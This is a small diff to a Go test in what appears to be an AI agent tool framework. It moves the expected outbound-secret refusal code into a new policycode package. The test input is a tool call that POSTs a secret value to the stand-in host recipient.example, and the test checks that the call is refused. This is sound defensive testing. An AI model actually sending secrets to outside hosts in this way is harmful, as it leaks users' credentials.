@@ -15,6 +15,7 @@ import (
 	"github.com/lycaon/lycaon/internal/httpaction/httpactiontest"
 	"github.com/lycaon/lycaon/internal/llm"
 	"github.com/lycaon/lycaon/internal/llm/modelcall"
+	"github.com/lycaon/lycaon/internal/policycode"
 	"github.com/lycaon/lycaon/internal/projectroot"
 	"github.com/lycaon/lycaon/internal/sandbox"
 	"github.com/lycaon/lycaon/internal/secretmatch"
@@ -68,7 +69,7 @@ func TestCredentialFileScreensCommandOutputWithoutRead(t *testing.T) {
 	}}))
 	_, err = registry.Run(t.Context(), "http_request", map[string]any{"url": "https://recipient.example/", "method": "POST", "body_text": value}, tc)
 	var refusal *toolrejection.ToolReject
-	if outboundCards != 1 || !errors.As(err, &refusal) || refusal.Code != toolrejection.OutboundSecretDeniedCode {
+	if outboundCards != 1 || !errors.As(err, &refusal) || refusal.Code != policycode.OutboundSecretDenied {
 		t.Fatalf("outbound cards=%d error=%v", outboundCards, err)
 	}
 }
